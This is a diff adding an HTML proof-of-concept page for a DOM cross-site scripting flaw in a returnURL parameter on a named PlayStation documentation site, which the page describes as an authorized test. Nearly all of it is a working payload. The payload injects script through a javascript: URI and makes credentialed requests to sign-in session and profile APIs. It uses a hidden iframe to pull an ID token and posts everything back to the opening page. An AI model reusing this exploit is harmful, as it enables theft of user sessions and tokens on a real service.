@@ -1,0 +1,33 @@
+<!doctype html><meta charset=utf-8><meta name="robots" content="noindex, nofollow"><title>PoC: learn.playstation.net returnURL</title>
+<body style="font:15px sans-serif;margin:24px">
+<h2>Proof of concept: DOM XSS on learn.playstation.net (returnURL)</h2>
+<p>Authorized security test. The button opens PlayStation's page. After a click on "Continue Browsing" there, script in that origin sends three read-only questions with cookies and posts the answers to this page. Nothing is stored or sent anywhere else.</p>
+<button id=b style="font-size:18px;padding:10px">1. Open PlayStation documentation</button>
+<button id=c style="font-size:18px;padding:10px">Control: ask the sign-in server from this website</button>
+<pre id=o style="white-space:pre-wrap;word-break:break-all;border:1px solid #999;padding:12px;min-height:80px"></pre>
+<script>
+const code = `
+(async()=>{
+const S='https://signin.playstation.net',D='https://learn-be.playstation.net',P='https://partners.playstation.net';
+const g=(u,h)=>fetch(u,{credentials:'include',headers:{Accept:'application/json',...h}}).then(async r=>r.status+' '+(await r.text())).catch(e=>'blocked: '+e);
+const r={origin:location.origin};
+r.docsUser=await g(D+'/api/user',{'x-zoomin-product':'portal'});
+r.signinSession=await g(S+'/api/v1/sessions/me');
+r.signinProfile=await g(S+'/api/v1/users/me');
+r.idToken=await new Promise(ok=>{
+const f=document.createElement('iframe');f.style.display='none';
+setTimeout(()=>ok('no answer in 20 s'),20000);
+addEventListener('message',e=>{if(e.source!==f.contentWindow||!e.data)return;
+if(e.data.type==='INIT_COMPLETE')f.contentWindow.postMessage({type:'GET_ID_TOKEN',data:'',source:'q7zk',environment:'prod'},P);
+if(/^GET_ID_TOKEN/.test(e.data.type))ok(e.data.type+' '+JSON.stringify(e.data.data))});
+f.src=P+'/global-session/prod/GSM-1.34.6-6489a1d3db83c64032a417c36f0963fb/iframe.6489a1d3db83c64032a417c36f0963fb.html?clientId=Z5DMNLp5Nb2i9WQfXDLf&viewRole=false&oktaEnv=prod&tabId=q7zk&origin=learn.playstation.net&locale=en-us&bypassCookiePhaseout=true';
+document.body.append(f)});
+opener.postMessage(r,'*');
+alert(document.domain);
+})()`.replace(/\n/g,' ');
+const u='https://learn.playstation.net/auth/page/localStorage/verify/q7zk@example.com?returnURL=javascript%3A%5Blocation%5D.map%28decodeURI%29.map%28setTimeout%29#%0A'+encodeURI(code);
+const log=s=>o.textContent+=s+'\n\n';
+b.onclick=()=>{window.open(u,'_blank');log('opened the link')};
+c.onclick=()=>fetch('https://signin.playstation.net/api/v1/sessions/me',{credentials:'include',headers:{Accept:'application/json'}}).then(async r=>log('control, '+location.origin+': '+r.status+' '+await r.text())).catch(e=>log('control, '+location.origin+': browser refused to hand over the answer ('+e+')'));
+onmessage=e=>log('message from '+e.origin+'\n'+JSON.stringify(e.data,null,1));
+</script>
